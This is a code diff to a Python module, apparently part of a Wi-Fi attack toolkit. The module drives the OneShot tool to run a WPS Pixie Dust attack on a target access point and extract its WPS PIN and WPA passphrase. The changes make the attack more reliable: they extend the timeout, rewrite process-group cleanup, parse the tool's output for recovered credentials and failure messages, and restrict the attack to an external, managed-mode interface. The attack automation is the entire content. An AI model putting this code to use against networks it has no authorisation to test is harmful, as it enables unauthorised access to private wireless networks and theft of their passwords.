@@ -14,13 +14,14 @@ import subprocess
 import time
 
 import config
+from attack import interface as iface_mod
 from attack import tools
 from attack.model import AttackEvent, EventType
 
 ONESHOT_DIR = os.path.join(config.PROJECT_DIR, "tools", "oneshot")
 ONESHOT_BIN = os.path.join(ONESHOT_DIR, "oneshot")
 ONESHOT_VULN = os.path.join(ONESHOT_DIR, "vulnwsc.txt")
-ONESHOT_MAX_SEC = 25
+ONESHOT_MAX_SEC = 45  # was 25 — cut off legitimate slow M1..M3 exchanges early
 
 # OneShot-C's only success output is credential_print():
 #   [+] WPS PIN: 45062193
@@ -57,21 +58,37 @@ def _kill_group(proc):
     (oneshot.c:806), so its popen'd wpa_supplicant survives any normal exit or
     SIGTERM of the parent and keeps holding the interface — the root cause of
     the RTL8822BU hard-wedging after a few OneShot runs."""
-    try:
-        pgid = os.getpgid(proc.pid)
-    except Exception:  # noqa: BLE001
-        pgid = None
+    # Popen(start_new_session=True) makes this child's PID its process-group
+    # ID. Do not look up a different group, or depend on the parent still
+    # being alive: its wpa_supplicant may outlive it and keep stdout open.
+    pgid = proc.pid
+    if type(pgid) is not int or pgid <= 1:
+        return
     for sig in (signal.SIGTERM, signal.SIGKILL):
         try:
-            if pgid is not None:
-                os.killpg(pgid, sig)
-            else:
-                proc.terminate() if sig == signal.SIGTERM else proc.kill()
+            os.killpg(pgid, sig)
+        except ProcessLookupError:
+            break
+        except OSError as e:
+            tools.log("oneshot cleanup failed: %s" % e)
+            break
+        try:
             proc.wait(timeout=3)
-            return
-        except Exception:  # noqa: BLE001
-            if sig == signal.SIGKILL:
-                return
+        except subprocess.TimeoutExpired:
+            pass
+        # The parent exiting does not prove its children exited. Always send
+        # SIGKILL to any remaining members of this child's dedicated group.
+    try:
+        proc.wait(timeout=3)
+    except subprocess.TimeoutExpired:
+        pass
+
+
+def is_external(iface):
+    """Fail closed when the requested radio is internal, missing or unknown."""
+    return any(name == iface and driver not in
+               (config.INTERNAL_DRIVER, "unknown", "", None)
+               for name, driver in iface_mod.get_interfaces())
 
 
 def kill_leftover_wpas(iface):
@@ -95,6 +112,11 @@ def run_pixie(iface, target, emit, stop_flag, timeout=60):
         return {"ok": False, "reason": "missing", "t": 0.0}
     if not iface or not bssid:
         return {"ok": False, "reason": "no iface", "t": 0.0}
+    if not is_external(iface):
+        tools.log("oneshot refused non-external iface: %s" % iface)
+        return {"ok": False, "reason": "no external iface", "t": 0.0}
+    if iface_mod.is_in_monitor(iface):
+        return {"ok": False, "reason": "not managed", "t": 0.0}
 
     cmd = [ONESHOT_BIN, "-i", iface, "-b", bssid, "-K", "-v",
            "--vuln-list", ONESHOT_VULN]
@@ -105,14 +127,45 @@ def run_pixie(iface, target, emit, stop_flag, timeout=60):
     try:
         proc = subprocess.Popen(
             cmd, stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
-            text=True, bufsize=1, start_new_session=True)
+            stdin=subprocess.DEVNULL, bufsize=0, start_new_session=True)
     except Exception as e:  # noqa: BLE001
         return {"ok": False, "reason": str(e)[:20], "t": 0.0}
 
     buf = []
     pin = psk = None
     reason = "timeout"
+    exit_code = None
+    pending = b""
     fd = proc.stdout.fileno()
+
+    def consume(line):
+        nonlocal pin, psk, reason
+        line = line.rstrip()
+        if line:
+            tools.log("oneshot: %s" % line[:200])
+            buf.append(line)
+        p, k = _parse_creds(line)
+        if p is not None:
+            pin = p
+        if k is not None:
+            psk = k
+            reason = "ok"
+            return True
+        if re.search(r"No suitable network found|Unable to connect|"
+                     r"Network not found", line, re.I):
+            reason = "no ap"
+            return True
+        if re.search(r"WPS pin not found|Pixie.?Dust.*fail|"
+                     r"offline attack failed", line, re.I):
+            reason = "pixie fail"
+            return True
+        if "Not enough data to run Pixie Dust" in line:
+            reason = "insufficient data"
+            return True
+        # NACK/WPS-FAIL end the initial exchange. single_connection() can
+        # still run Pixiewps using the gathered data after that exchange.
+        return False
+
     try:
         while (time.time() - start) < timeout:
             if stop_flag and stop_flag.is_set():
@@ -123,50 +176,39 @@ def run_pixie(iface, target, emit, stop_flag, timeout=60):
             if not ready:
                 emit(AttackEvent(EventType.PHASE, essid=essid, bssid=bssid,
                                  phase="OSHOT", countdown=left, cd_max=timeout))
-                if proc.poll() is not None:
+                exit_code = proc.poll()
+                if exit_code is not None:
                     break
                 continue
-            line = proc.stdout.readline()
-            if not line:
-                if proc.poll() is not None:
-                    break
-                continue
-            line = line.rstrip()
-            if line:
-                tools.log("oneshot: %s" % line[:200])
-                buf.append(line)
-            p, k = _parse_creds(line)
-            if p is not None:
-                pin = p
-            if k is not None:
-                psk = k
-                reason = "ok"
+            # TextIO.readline() can buffer data that select() cannot see, or
+            # block past the deadline on a partial line. Read ready bytes and
+            # retain partial lines ourselves instead.
+            chunk = os.read(fd, 8192)
+            if not chunk:
+                exit_code = proc.poll()
                 break
-            if re.search(r"No suitable network found|Unable to connect|"
-                         r"Network not found", line, re.I):
-                reason = "no ap"
-                break
-            if re.search(r"WPS pin not found|Pixie.?Dust.*fail|"
-                         r"offline attack failed", line, re.I):
-                reason = "pixie fail"
+            lines = (pending + chunk).split(b"\n")
+            pending = lines.pop()
+            if any(consume(line.decode(errors="replace")) for line in lines):
                 break
         else:
             reason = "timeout"
     finally:
         _kill_group(proc)
 
-    rest = ""
+    rest = b""
     try:
         if proc.stdout:
-            rest = proc.stdout.read() or ""
+            rest = proc.stdout.read() or b""
     except Exception:  # noqa: BLE001
         pass
-    if rest:
-        p, k = _parse_creds(rest)
-        if p is not None:
-            pin = p
-        if k is not None:
-            psk = k
+    for line in (pending + rest).decode(errors="replace").splitlines():
+        consume(line)
+    proc.stdout.close()
+    if reason == "timeout" and exit_code is not None:
+        reason = "no result" if exit_code == 0 else "exit %s" % exit_code
+    tools.log("oneshot done: iface=%s exit=%s reason=%s" % (
+        iface, exit_code, reason))
     t = time.time() - start
     if psk is not None:
         return {"ok": True, "psk": psk, "pin": pin, "reason": "ok", "t": t}
